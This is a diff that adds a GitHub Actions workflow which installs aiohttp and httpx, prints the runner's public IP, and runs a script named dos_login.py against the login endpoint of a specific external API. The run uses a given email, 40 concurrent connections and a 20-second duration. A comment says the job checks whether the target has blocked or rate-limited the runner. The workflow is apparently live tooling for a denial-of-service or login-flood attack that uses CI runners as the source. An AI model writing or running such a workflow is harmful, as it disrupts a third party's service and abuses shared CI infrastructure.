@@ -1,0 +1,27 @@
+name: diag
+
+# 单 job 快速诊断: 40 并发 20 秒, 输出 /health 探测延迟 + 状态码分布 (用于确认 runner 出口是否被目标封/限速)
+on:
+  workflow_dispatch:
+    inputs:
+      conc:
+        default: "40"
+      duration:
+        default: "20"
+
+jobs:
+  diag:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - name: deps
+        run: python3 -m pip install --quiet aiohttp httpx
+      - name: diag
+        run: |
+          echo "== runner ip =="; curl -s -m 8 https://ifconfig.me || true; echo
+          python3 dos_login.py --url "https://api.xjzznb.xyz/api/v1/auth/login" --email "3694512240@qq.com" \
+            --concurrency "${{ inputs.conc }}" --duration "${{ inputs.duration }}" --probe
